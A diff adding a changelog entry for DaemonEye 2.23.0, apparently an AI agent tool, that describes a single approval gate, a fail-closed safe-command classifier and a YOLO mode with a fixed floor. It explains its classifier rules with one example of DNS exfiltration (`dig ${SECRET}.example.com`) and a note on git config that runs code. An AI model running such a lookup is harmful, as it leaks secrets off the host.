@@ -6,6 +6,90 @@ From 2.0 on, each milestone close is a minor release (M28 → 2.1.0, M29 →
 2.2.0, …); fixes between closes are patch releases. See `REXYMCP.md`
 § Versioning.
 
+## [2.23.0] — 2026-12-19 — M51 One approval gate
+
+Every action DaemonEye asks you about now goes through one daemon-side
+approval gate: one panel, one wire frame, and one `[approvals]` table that
+sets each of the 24 gates to `ask`, `allow` or `deny`. Read-only commands
+are approved by a safe-command classifier, and an explicit YOLO mode approves
+the rest, up to a fixed floor. **Commands now default to `safe`:** a fresh
+install asks for commands that 2.22.0 ran silently. The retrospective is in
+`docs/dev/milestones/M51-approvals/README.md`.
+
+### Changed (behaviour)
+- **`commands = "safe"` is the default.** Read-only commands (`ls`,
+  `uname`, `git status`, …) run unasked; every other non-sudo command asks.
+  In 2.22.0 every non-sudo command ran unasked. Set `[approvals] commands =
+  "allow"` to go back.
+  - The classifier fails closed: a substitution, a redirection, an
+    unresolved `$NAME` inside a word, a comment, a control character or an
+    unclosed quote asks.
+  - Network lookups (`dig`, `host`, `nslookup`, `ping`) are not safe:
+    `dig ${SECRET}.example.com` would send a variable off the host.
+  - In an untrusted repository a read-only `git` command can still run
+    code the repository's config names (`core.fsmonitor`, `core.pager`).
+- **No human, no approval.** A call that would ask is refused when nobody
+  can answer: `daemoneye ask` and an auto-turn nobody is watching. The
+  refusal names the gate and how to allow it.
+- **Budgets count auto-approvals.** A call approved by `allow`, `safe` or
+  YOLO counts against the per-turn, per-session and per-tool caps. Only a
+  call a person answered is exempt, and once a budget is spent only a person
+  can approve.
+- **Session grants live in the daemon.** `[A]` grants and `/approvals`
+  overrides survive `chat --resume` while the daemon runs. They are never
+  written to disk, and a ghost never holds one.
+- **The IPC protocol is bumped to 2.** One `ApprovalPrompt` /
+  `ApprovalResponse` pair replaces the fourteen per-tool prompt frames.
+  Restart the daemon and the clients together after upgrading.
+
+### Added
+- **`[approvals]` covers every gate.** One key per gate: `commands`,
+  `sudo`, `remote_commands`, `remote_sudo`, `user_shell`, `new_hosts`,
+  `sandbox_escape`, `file_edits`, `sudo_file_edits`, `scripts`,
+  `runbooks`, `agents`, `deletes`, `schedules`, `ghost_spawn`, `mcp`,
+  `sandbox_shells`, `sandbox_runs`, `sandbox_changes`, `fit`, `skills`,
+  `kits`, `config` and `restart`.
+  - Each is `ask`, `allow` or `deny` (`commands` and `remote_commands`
+    also take `safe`), and a `reload` applies a change.
+  - `deny` beats everything, YOLO included.
+  - `[approvals.safe_commands] add` / `remove` tune the classifier.
+  - The schema, the generated config reference and `config explain` cover
+    every key.
+- **One approval panel.** Every gate asks with the same panel: a title
+  naming the gate, where the call runs, the subject or a coloured diff
+  (Ctrl+O shows the whole diff), and `[Y]es` / `[A]pprove for <scope>` /
+  `[N]o`, or a typed message to redirect. A command the classifier did not
+  pass says why.
+- **YOLO.** `daemoneye chat --yolo`, `/approvals yolo on` or `[approvals]
+  yolo = true` approve every call that would otherwise ask.
+  - The floor is still asked, and no setting lowers it: `restart_daemon`,
+    a command to an unconfigured host, a ghost reaching outside its sandbox,
+    credential prompts, and any change to `[approvals]` itself, so the AI
+    can never widen its own gates.
+  - A gate set to `deny` stays refused, and ghosts never inherit YOLO.
+  - The status bar shows a red `YOLO` badge the whole time it is on.
+- **`/approvals`** lists every gate with its mode, where the mode came
+  from (`config`, `session`, `yolo` or `floor`) and the session's
+  grants. `<gate> on|ask|off` overrides a gate for the session (never a
+  config `deny`), `revoke <gate>` and `revoke all` forget grants, and
+  `yolo on|off` toggles YOLO.
+- **The status bar** draws the daemon's view of the grants: a command
+  `allow` shows as a red `💻 cmds` grant.
+- **An `approval` event** records every decision that did not ask: the
+  gate, the tool, the session, the decision and its source, with a masked
+  one-line subject.
+- **`doctor` has an approvals row.** It warns while `yolo = true` is set.
+
+### Removed
+- `SessionApproval`, the client-side grant state, and the fourteen
+  per-tool prompt frames. The `/approvals host` subcommand is gone:
+  per-host grants come from the panel's `[A]`.
+
+### Deprecated
+- The boolean `[approvals]` form (`scripts = true`). It still loads, with
+  a warning naming the string to write. `allow` on a floor gate refuses
+  the config.
+
 ## [2.22.0] — 2026-12-17 — M50 Live sandboxes
 
 M50 Live sandboxes lets the agent and the user launch a script, a command or a
